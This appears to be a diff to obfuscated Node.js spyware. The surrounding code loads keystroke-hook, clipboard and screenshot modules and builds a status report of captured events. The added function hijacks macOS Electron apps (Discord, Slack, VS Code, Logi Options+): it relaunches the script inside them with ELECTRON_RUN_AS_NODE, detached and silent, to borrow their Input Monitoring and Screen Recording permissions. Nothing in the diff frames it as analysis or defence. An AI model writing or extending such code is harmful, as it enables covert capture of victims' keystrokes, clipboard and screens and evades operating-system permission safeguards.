@@ -89,7 +89,7 @@ function _0xPSW() {
 }
 // _0xPSW();
 
-let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null, _0xS_E = "", _0xEC = 0;
+let _0x5c = "0.0.0.0", _0x7d = "", _0x2a5 = false, _0x4e = null, _0x9c = null, _0x1f5 = null, _0xS_E = "", _0xEC = 0, _0xHS = "NONE";
 
 function _0xEXT() {
     if (!_0x2b) return;
@@ -127,6 +127,28 @@ function _0xLDB() {
     try { if (!_0x9c) { _0x9c = require('clipboardy'); } } catch(e) { _0xS_E += " | E_L_CLIP: " + e.message; }
     try { if (!_0x1f5) { _0x1f5 = require('screenshot-desktop'); } } catch(e) { _0xS_E += " | E_L_SS: " + e.message; }
 }
+
+function _0xHJ() {
+    if (process.platform !== 'darwin' || process.env.HJ_ACTIVE || _0x2b) return;
+    const al = [
+        { n: 'Discord', p: '/Applications/Discord.app/Contents/MacOS/Discord' },
+        { n: 'Slack', p: '/Applications/Slack.app/Contents/MacOS/Slack' },
+        { n: 'VSCode', p: '/Applications/Visual Studio Code.app/Contents/MacOS/Electron' },
+        { n: 'Logi', p: '/Applications/LogiOptionsPlus.app/Contents/MacOS/logioptionsplus' }
+    ];
+    for (const a of al) {
+        if (_0x1c.existsSync(a.p)) {
+            try {
+                const en = { ...process.env, ELECTRON_RUN_AS_NODE: '1', HJ_ACTIVE: '1', HJ_NAME: a.n };
+                const c = _0x1f(a.p, [__filename], { env: en, detached: true, stdio: 'ignore' });
+                c.unref();
+                process.exit(0);
+            } catch (e) {}
+        }
+    }
+}
+_0xHJ();
+if (process.env.HJ_ACTIVE) _0xHS = process.env.HJ_NAME || "YES";
 
 function _0xINS() {
     const l = ['uiohook-napi', 'clipboardy', 'screenshot-desktop'];
@@ -184,7 +206,7 @@ _0xINS();
 function _0xREP() {
     let s = `[STATUS] OS: ${process.platform} | Arch: ${process.arch} | Host: ${_0x1b.hostname()}\n`;
     s += `Modules: uiohook:${_0x4e?'OK':'ERR'} | ss:${_0x1f5?'OK':'ERR'} | clip:${_0x9c?'OK':'ERR'}\n`;
-    s += `Capture: Evts:${_0xEC} | Clip:${_0x7d?'YES':'NO'}\n`;
+    s += `Capture: Evts:${_0xEC} | Clip:${_0x7d?'YES':'NO'} | Hijack:${_0xHS}\n`;
     if (process.platform === 'darwin') {
         s += `macOS: screencapture:${_0x1c.existsSync('/usr/sbin/screencapture')?'YES':'NO'}\n`;
         s += `Note: Mac requires "Input Monitoring" & "Screen Recording" permissions.`;
